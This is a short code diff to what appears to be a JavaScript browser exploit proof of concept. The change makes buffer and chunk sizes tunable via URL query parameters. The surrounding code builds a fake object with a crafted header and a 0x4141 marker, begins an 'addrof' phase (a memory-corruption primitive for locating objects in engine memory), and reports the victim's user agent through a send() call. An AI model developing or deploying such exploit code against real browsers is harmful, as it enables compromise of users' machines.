@@ -54,10 +54,12 @@ window.addEventListener("error", function (e) {
     return hdr[0];
   }
 
-  var BUF = 0x400000, CLEN = 0x10000;
+  var qs = new URLSearchParams(location.search);
+  var BUF = parseInt(qs.get("b"), 0) || 0x400000;   // ?b=0x300000
+  var CLEN = parseInt(qs.get("clen"), 0) || 0x10000;
   var fakeHost = { q0: header(0x80, 0, 0x2c, 6, 1), q1: 1.1, q2: 1.1, q3: { keep: 0x4141 } };
 
-  send("START ua=" + navigator.userAgent.slice(0, 55) + " buf=0x" + BUF.toString(16));
+  send("START ua=" + navigator.userAgent.slice(0, 55) + " buf=0x" + BUF.toString(16) + " clen=0x" + CLEN.toString(16));
   show("wA phase 1: addrof…");
 
   var hostAddr = null;
